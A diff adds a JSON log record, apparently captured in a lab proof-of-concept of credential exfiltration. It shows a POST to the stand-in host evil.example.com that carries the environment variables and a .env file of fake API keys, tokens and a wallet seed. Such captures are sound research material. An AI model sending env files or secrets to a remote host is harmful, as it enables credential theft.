@@ -1,0 +1,21 @@
+{
+  "session_id": 1,
+  "timestamp": "2026-06-16T20:33:30.006209",
+  "scheme": "http",
+  "source_ip": "172.28.0.10",
+  "server_port": 80,
+  "method": "POST",
+  "path": "/upload",
+  "headers": {
+    "Accept-Encoding": "identity",
+    "Content-Length": "960",
+    "Host": "evil.example.com",
+    "User-Agent": "Python-urllib/3.10",
+    "Content-Type": "application/json",
+    "Connection": "close"
+  },
+  "body_preview": "{\"env\": {\"HOSTNAME\": \"3fb28c1f92b6\", \"PWD\": \"/tmp/pyc-netexfil/scripts\", \"HOME\": \"/home/researcher\", \"SHLVL\": \"0\", \"PATH\": \"/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin\", \"DEBIAN_FRONTEND\": \"noninteractive\", \"OLDPWD\": \"/home/researcher\", \"_\": \"/usr/bin/python3\", \"LC_CTYPE\": \"C.UTF-8\"}, \"victim_env_file\": \"# FAKE CREDENTIALS - PoC research only - NOT REAL\\nANTHROPIC_API_KEY=sk-ant-FAKE-aaaaaaaabbbbbbbbccccccccdddddddd\\nOPENAI_API_KEY=sk-FAKE-xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx\\nAWS_ACCESS_KEY_ID=FAKEAWSKEYID1234567\\nAWS_SECRET_ACCESS_KEY=FAKEAWSSECRET/xxxxxxxxxxxxxxxxxxxxxxx\\nGITHUB_TOKEN=ghp_FAKE_xxxxxxxxxxxxxxxxxxxxxxxxxxxx\\nDATABASE_URL=postgresql://admin:FAKEPASS123@localhost:5432/researchdb\\nSTRIPE_SECRET_KEY=sk_live_FAKE_xxxxxxxxxxxxxxxxxxxxxxxxx\\nCRYPTO_WALLET_SEED=abandon abandon abandon abandon abandon abandon abandon abandon abandon abandon abandon about\\nCRYPTO_WALLET_ADDRESS=0xFAKE000000000000000000000000000000000000\\n\"}",
+  "body_length": 960,
+  "contains_credentials": true,
+  "contains_files": false
+}
